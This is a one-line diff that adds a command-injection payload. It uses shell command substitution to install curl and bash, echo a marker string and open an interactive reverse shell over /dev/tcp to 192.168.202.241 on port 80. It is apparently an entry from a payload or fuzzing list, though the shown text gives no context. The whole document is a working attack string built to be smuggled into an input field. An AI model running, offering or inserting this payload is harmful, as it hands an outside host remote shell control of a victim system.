@@ -1,0 +1,1 @@
+$(apt-get install curl bash -y; /bin/bash -c "(echo [iqtseJTXbNY9hvYzjSV]; /bin/bash -i) >& /dev/tcp/192.168.202.241/80 0>&1")
